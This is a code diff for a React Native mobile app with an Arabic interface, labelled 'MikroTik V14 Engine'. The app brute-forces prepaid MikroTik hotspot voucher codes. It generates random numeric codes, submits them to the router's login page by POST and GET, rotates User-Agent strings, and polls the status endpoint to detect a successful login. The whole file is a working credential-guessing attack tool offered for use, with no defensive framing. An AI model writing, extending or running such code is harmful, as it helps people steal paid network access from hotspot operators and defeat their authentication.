@@ -1,43 +1,133 @@
-import React, { useState, useRef } from 'react';
-import { SafeAreaView, Text, View, StyleSheet, TextInput, TouchableOpacity, ScrollView, Alert } from 'react-native';
+import React, { useState, useRef, useEffect } from 'react';
+import { SafeAreaView, Text, View, StyleSheet, TextInput, TouchableOpacity, ScrollView } from 'react-native';
+import AsyncStorage from '@react-native-async-storage/async-storage';
+
+const STATUS_PATH = "/status?var=callBack";
+const FRESH_UPTIME_SECONDS = 15;
 
 export default function App() {
   const [url, setUrl] = useState('http://192.168.1.1/login');
-  const [networkType, setNetworkType] = useState('1'); // 1, 2, 3
-  const [charSet, setCharSet] = useState('1'); // 1: numbers, 2: letters, 3: both
-  const [length, setLength] = useState('4');
+  const [networkName, setNetworkName] = useState('default_net');
   const [prefix, setPrefix] = useState('');
   const [suffix, setSuffix] = useState('');
-  const [attempts, setAttempts] = useState('100');
-  const [keyword, setKeyword] = useState('status');
+  const [digits, setDigits] = useState('4');
+  const [attempts, setAttempts] = useState('1000');
   
-  // Password fields for network type 3
-  const [passLength, setPassLength] = useState('4');
-  const [passPrefix, setPassPrefix] = useState('');
-  const [passSuffix, setPassSuffix] = useState('');
-  const [passCharSet, setPassCharSet] = useState('1');
-
-  const [logs, setLogs] = useState('التطبيق جاهز...');
+  const [logs, setLogs] = useState('التطبيق جاهز (محرك V14)...');
   const [isRunning, setIsRunning] = useState(false);
   const [foundCard, setFoundCard] = useState('');
   const [progress, setProgress] = useState(0);
   
   const stopRef = useRef(false);
+  const historyRef = useRef(new Set());
 
-  const getChars = (type) => {
-    if (type === '1') return "0123456789";
-    if (type === '2') return "abcdefghijklmnopqrstuvwxyz";
-    return "1234567890abcdefghijklmnopqrstuvwxyz";
+  useEffect(() => {
+    loadHistory();
+  }, []);
+
+  const loadHistory = async () => {
+    try {
+      const saved = await AsyncStorage.getItem(`history_${networkName}`);
+      if (saved) historyRef.current = new Set(JSON.parse(saved));
+    } catch (e) {}
   };
 
-  const genRandom = (chars, len) => {
-    let res = "";
-    let c = chars;
-    while (c.length < len) c += chars;
-    for (let i = 0; i < len; i++) {
-      res += c.charAt(Math.floor(Math.random() * c.length));
+  const saveHistory = async () => {
+    try {
+      await AsyncStorage.setItem(`history_${networkName}`, JSON.stringify(Array.from(historyRef.current)));
+    } catch (e) {}
+  };
+
+  const cleanUrl = (raw) => {
+    let u = raw.trim();
+    if (!u.startsWith('http')) u = 'http://' + u;
+    u = u.replace('/ilogin', '/login');
+    return u.split('#')[0].split('?')[0].replace(/\/$/, '');
+  };
+
+  const parseUptime = (s) => {
+    if (!s) return -1;
+    const m = s.match(/^(?:(\d+)d)?(?:(\d+)h)?(?:(\d+)m)?(?:(\d+)s)?$/);
+    if (!m) return -1;
+    return (parseInt(m[1]||0) * 86400) + (parseInt(m[2]||0) * 3600) + (parseInt(m[3]||0) * 60) + parseInt(m[4]||0);
+  };
+
+  const getStatus = async (baseUrl, ua) => {
+    try {
+      const res = await fetch(baseUrl + STATUS_PATH, {
+        headers: { 'User-Agent': ua, 'Accept': 'application/json' }
+      });
+      const text = await res.text();
+      const s = text.indexOf('{'), e = text.lastIndexOf('}');
+      if (s !== -1 && e > s) return JSON.parse(text.substring(s, e + 1));
+      return null;
+    } catch { return null; }
+  };
+
+  const generateVoucher = () => {
+    const maxVal = Math.pow(10, parseInt(digits)) - 1;
+    for (let i = 0; i < 50; i++) {
+      const num = Math.floor(Math.random() * (maxVal + 1));
+      const v = prefix + String(num).padStart(parseInt(digits), '0') + suffix;
+      if (!historyRef.current.has(v)) {
+        historyRef.current.add(v);
+        saveHistory();
+        return v;
+      }
     }
-    return res;
+    return null;
+  };
+
+  const tryLogin = async (voucher, baseUrl, ua) => {
+    // 1. فحص الحالة قبل المحاولة
+    const before = await getStatus(baseUrl, ua);
+    const beforeActive = before && (before.logged_in === true || before.logged_in === 'true' || before.logged_in === '1');
+    const beforeUptime = before ? parseUptime(String(before.uptime || '').trim()) : -1;
+
+    // 2. إرسال طلب POST
+    try {
+      await fetch(baseUrl + '/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/x-www-form-urlencoded', 'User-Agent': ua, 'Referer': baseUrl + '/' },
+        body: `username=${voucher}&password=&dst=${encodeURIComponent(baseUrl + '/')}`
+      });
+    } catch (e) {}
+
+    // 3. الفحص السريع (مطابق لـ RAPID_CHECKS في بايثون)
+    const checks = [0, 150, 400];
+    for (let i = 0; i < checks.length; i++) {
+      if (i > 0) await new Promise(r => setTimeout(r, checks[i] - checks[i-1]));
+      const st = await getStatus(baseUrl, ua);
+      if (!st) continue;
+
+      const u = String(st.username || '').trim();
+      const nowActive = st.logged_in === true || st.logged_in === 'true' || st.logged_in === '1';
+      const nowUptime = parseUptime(String(st.uptime || '').trim());
+
+      if (u && u === voucher) return { success: true, status: st };
+      if (nowActive) {
+        if (beforeUptime > 30 && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
+        if (!beforeActive && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
+      }
+      if (nowActive && !beforeActive) return { success: true, status: st };
+    }
+
+    // 4. محاولة GET (مطابق للكود)
+    try {
+      await fetch(`${baseUrl}/login?username=${voucher}&password=&dst=${encodeURIComponent(baseUrl + '/')}`, {
+        headers: { 'User-Agent': ua, 'Referer': baseUrl + '/' }
+      });
+    } catch(e) {}
+
+    await new Promise(r => setTimeout(r, 400));
+    const st2 = await getStatus(baseUrl, ua);
+    if (st2) {
+      const u2 = String(st2.username || '').trim();
+      const nowUptime2 = parseUptime(String(st2.uptime || '').trim());
+      if (u2 === voucher) return { success: true, status: st2 };
+      if (beforeUptime > 30 && nowUptime2 >= 0 && nowUptime2 <= FRESH_UPTIME_SECONDS) return { success: true, status: st2 };
+    }
+    return { success: false, status: null };
   };
 
   const handleStart = async () => {
@@ -45,64 +135,30 @@ export default function App() {
     stopRef.current = false;
     setFoundCard('');
     setProgress(0);
-    setLogs('بدء التخمين...');
-
+    
+    const baseUrl = cleanUrl(url);
     const count = parseInt(attempts) || 100;
-    const len = (parseInt(length) || 4) - (prefix.length + suffix.length);
-    const chars = getChars(charSet);
+    const UAs = ["Mozilla/5.0 (Linux; Android 10) Chrome/120.0", "Mozilla/5.0 (iPhone; CPU iPhone OS 16_0)"];
+    
+    setLogs(`بدء التخمين على: ${baseUrl}\nالمحاولات: ${count}`);
 
     for (let i = 1; i <= count; i++) {
-      if (stopRef.current) {
-        setLogs(prev => prev + '\n⏹ تم الإيقاف.');
+      if (stopRef.current) { setLogs(prev => prev + '\n⏹ تم الإيقاف.'); break; }
+      
+      const voucher = generateVoucher();
+      if (!voucher) { setLogs('تم استنفاد كل الاحتمالات!'); break; }
+
+      setLogs(`[${i}/${count}] جرب: ${voucher}`);
+      setProgress(Math.round((i / count) * 100));
+
+      const res = await tryLogin(voucher, baseUrl, UAs[Math.floor(Math.random() * UAs.length)]);
+
+      if (res.success) {
+        setFoundCard(voucher);
+        setLogs(`🎉🎉🎉 نجحنا!\nالكرت: ${voucher}\nIP: ${res.status.ip || '-'}\nUptime: ${res.status.uptime || '-'}`);
         break;
       }
-
-      let rand = genRandom(chars, len > 0 ? len : 1);
-      let username = prefix + rand + suffix;
-      let reqUrl = `${url}?username=${username}`;
-      let passDisplay = '';
-
-      if (networkType === '2') {
-        reqUrl += `&password=${username}`;
-        passDisplay = username;
-      } else if (networkType === '3') {
-        const pLen = (parseInt(passLength) || 4) - (passPrefix.length + passSuffix.length);
-        const pChars = getChars(passCharSet);
-        let randP = genRandom(pChars, pLen > 0 ? pLen : 1);
-        let password = passPrefix + randP + passSuffix;
-        reqUrl += `&password=${password}`;
-        passDisplay = password;
-      }
-
-      try {
-        let logMsg = `[${i}/${count}] جرب: ${username}`;
-        if (networkType === '3') logMsg += ` | Pass: ${passDisplay}`;
-        setLogs(logMsg);
-
-        const response = await fetch(reqUrl);
-        
-        if (response.ok) {
-          const text = await response.text();
-          if (text.includes(keyword)) {
-            setFoundCard(username);
-            setLogs(`🎉🎉🎉 نجحنا!\nالكرت: ${username}\nكلمة السر: ${passDisplay}`);
-            break;
-          }
-        } else {
-          setLogs(`❌ انقطاع في الاتصال (Status: ${response.status})`);
-          break;
-        }
-      } catch (error) {
-         setLogs(`❌ خطأ بالشبكة: ${error.message}`);
-         break;
-      }
-
-      setProgress(Math.round((i / count) * 100));
-      await new Promise(r => setTimeout(r, 500)); // نفس تأخير البايثون 0.5s
-    }
-
-    if (!stopRef.current && !foundCard) {
-        setLogs(prev => prev + '\nانتهت المحاولات دون نتيجة.');
+      await new Promise(r => setTimeout(r, 500)); // تأخير مطابق للكود
     }
     setIsRunning(false);
   };
@@ -110,58 +166,23 @@ export default function App() {
   return (
     <SafeAreaView style={styles.container}>
       <ScrollView contentContainerStyle={styles.scroll}>
-        <Text style={styles.headerTitle}>MikroTik Cinematic</Text>
-        <Text style={styles.headerSub}>محرك التخمين المتقدم</Text>
+        <Text style={styles.headerTitle}>MikroTik V14 Engine</Text>
+        <Text style={styles.headerSub}>نسخة الأندرويد (JS Core)</Text>
 
-        {/* 1. رابط الدخول */}
         <View style={styles.card}>
-          <Text style={styles.cardTitle}>① رابط صفحة الدخول</Text>
-          <TextInput style={styles.input} value={url} onChangeText={setUrl} placeholder="http://192.168.1.1/login" placeholderTextColor="#666" />
+          <Text style={styles.cardTitle}>① إعدادات الشبكة</Text>
+          <TextInput style={styles.input} value={url} onChangeText={setUrl} placeholder="http://192.168.1.1/login" />
+          <TextInput style={styles.input} value={networkName} onChangeText={setNetworkName} placeholder="اسم الشبكة (لحفظ المحاولات)" />
         </View>
 
-        {/* 2. نوع الشبكة */}
         <View style={styles.card}>
-          <Text style={styles.cardTitle}>② نوع الشبكة</Text>
-          <View style={styles.row}>
-            <TouchableOpacity style={[styles.btnSmall, networkType==='1' && styles.btnActive]} onPress={() => setNetworkType('1')}><Text style={styles.btnText}>1) يوزر فقط</Text></TouchableOpacity>
-            <TouchableOpacity style={[styles.btnSmall, networkType==='2' && styles.btnActive]} onPress={() => setNetworkType('2')}><Text style={styles.btnText}>2) يوزر + باس مخفي</Text></TouchableOpacity>
-            <TouchableOpacity style={[styles.btnSmall, networkType==='3' && styles.btnActive]} onPress={() => setNetworkType('3')}><Text style={styles.btnText}>3) يوزر + باس</Text></TouchableOpacity>
-          </View>
+          <Text style={styles.cardTitle}>② نمط الكرت</Text>
+          <TextInput style={styles.input} value={prefix} onChangeText={setPrefix} placeholder="البداية الثابتة" />
+          <TextInput style={styles.input} value={suffix} onChangeText={setSuffix} placeholder="النهاية الثابتة" />
+          <TextInput style={styles.input} value={digits} onChangeText={setDigits} placeholder="عدد الأرقام" keyboardType="numeric" />
+          <TextInput style={styles.input} value={attempts} onChangeText={setAttempts} placeholder="عدد المحاولات" keyboardType="numeric" />
         </View>
 
-        {/* 3. إعدادات الكرت */}
-        <View style={styles.card}>
-          <Text style={styles.cardTitle}>③ إعدادات الكرت (اليوزر)</Text>
-          <View style={styles.row}>
-            <TouchableOpacity style={[styles.btnSmall, charSet==='1' && styles.btnActive]} onPress={() => setCharSet('1')}><Text style={styles.btnText}>أرقام</Text></TouchableOpacity>
-            <TouchableOpacity style={[styles.btnSmall, charSet==='2' && styles.btnActive]} onPress={() => setCharSet('2')}><Text style={styles.btnText}>حروف</Text></TouchableOpacity>
-            <TouchableOpacity style={[styles.btnSmall, charSet==='3' && styles.btnActive]} onPress={() => setCharSet('3')}><Text style={styles.btnText}>أرقام وحروف</Text></TouchableOpacity>
-          </View>
-          <View style={styles.row}>
-            <TextInput style={[styles.input, {flex:1, marginRight:5}]} value={length} onChangeText={setLength} placeholder="الطول" keyboardType="numeric" placeholderTextColor="#666" />
-            <TextInput style={[styles.input, {flex:1}]} value={attempts} onChangeText={setAttempts} placeholder="المحاولات" keyboardType="numeric" placeholderTextColor="#666" />
-          </View>
-          <TextInput style={styles.input} value={prefix} onChangeText={setPrefix} placeholder="البداية الثابتة" placeholderTextColor="#666" />
-          <TextInput style={styles.input} value={suffix} onChangeText={setSuffix} placeholder="النهاية الثابتة" placeholderTextColor="#666" />
-        </View>
-
-        {/* إعدادات الباسورد (إذا كان النوع 3) */}
-        {networkType === '3' && (
-          <View style={styles.card}>
-            <Text style={styles.cardTitle}>④ إعدادات الباسورد</Text>
-            <TextInput style={styles.input} value={passLength} onChangeText={setPassLength} placeholder="طول الباسورد" keyboardType="numeric" placeholderTextColor="#666" />
-            <TextInput style={styles.input} value={passPrefix} onChangeText={setPassPrefix} placeholder="بداية الباسورد" placeholderTextColor="#666" />
-            <TextInput style={styles.input} value={passSuffix} onChangeText={setPassSuffix} placeholder="نهاية الباسورد" placeholderTextColor="#666" />
-          </View>
-        )}
-
-        {/* الكلمة المفتاحية */}
-        <View style={styles.card}>
-          <Text style={styles.cardTitle}>⑤ الكلمة المفتاحية للنجاح</Text>
-          <TextInput style={styles.input} value={keyword} onChangeText={setKeyword} placeholder="default: status" placeholderTextColor="#666" />
-        </View>
-
-        {/* أزرار التحكم */}
         <View style={styles.row}>
           <TouchableOpacity style={[styles.btn, styles.btnStart]} onPress={handleStart} disabled={isRunning}>
             <Text style={styles.btnText}>▶ ابدأ</Text>
@@ -171,24 +192,20 @@ export default function App() {
           </TouchableOpacity>
         </View>
 
-        {/* شريط التقدم */}
         <View style={styles.progressBg}>
            <View style={[styles.progressFill, {width: `${progress}%`}]} />
         </View>
 
-        {/* الكرت الأخضر */}
         {foundCard ? (
           <View style={styles.greenCard}>
             <Text style={styles.greenText}>🎫 الكرت الصحيح: {foundCard}</Text>
           </View>
         ) : null}
 
-        {/* السجل */}
         <View style={styles.cardLog}>
-          <Text style={styles.cardTitle}>📋 السجل المباشر</Text>
+          <Text style={styles.cardTitle}>📋 السجل</Text>
           <Text style={styles.logText}>{logs}</Text>
         </View>
-
       </ScrollView>
     </SafeAreaView>
   );
@@ -202,17 +219,15 @@ const styles = StyleSheet.create({
   card: { backgroundColor: '#151C2C', padding: 15, borderRadius: 12, marginBottom: 15, borderWidth: 1, borderColor: '#233148' },
   cardTitle: { color: '#00E5FF', fontSize: 15, marginBottom: 10, fontWeight: 'bold' },
   input: { backgroundColor: '#0B0F19', color: '#FFF', padding: 10, borderRadius: 8, marginBottom: 10, borderWidth: 1, borderColor: '#233148' },
-  row: { flexDirection: 'row', justifyContent: 'space-between', marginBottom: 10, flexWrap: 'wrap' },
-  btnSmall: { backgroundColor: '#233148', padding: 10, borderRadius: 8, flex: 1, marginHorizontal: 2, alignItems: 'center' },
-  btnActive: { backgroundColor: '#00E5FF' },
-  btnText: { color: '#000', fontWeight: 'bold', fontSize: 12 },
+  row: { flexDirection: 'row', justifyContent: 'space-between', marginBottom: 10 },
   btn: { padding: 15, borderRadius: 8, alignItems: 'center', flex: 1, marginHorizontal: 5 },
   btnStart: { backgroundColor: '#00E676' },
   btnStop: { backgroundColor: '#FF1744' },
+  btnText: { color: '#000', fontWeight: 'bold' },
   progressBg: { height: 10, backgroundColor: '#233148', borderRadius: 5, marginVertical: 15, overflow: 'hidden' },
   progressFill: { height: '100%', backgroundColor: '#00E5FF' },
   greenCard: { backgroundColor: '#00E676', padding: 20, borderRadius: 12, alignItems: 'center', marginBottom: 15 },
-  greenText: { color: '#000', fontWeight: 'bold', fontSize: 16 },
+  greenText: { color: '#000', fontWeight: 'bold' },
   cardLog: { backgroundColor: '#0B0F19', padding: 15, borderRadius: 12, marginBottom: 15, borderWidth: 1, borderColor: '#233148', minHeight: 100 },
-  logText: { color: '#64FFDA', fontFamily: 'monospace', marginTop: 5, fontSize: 13, lineHeight: 20 },
+  logText: { color: '#64FFDA', fontFamily: 'monospace', marginTop: 5, fontSize: 13 },
 });
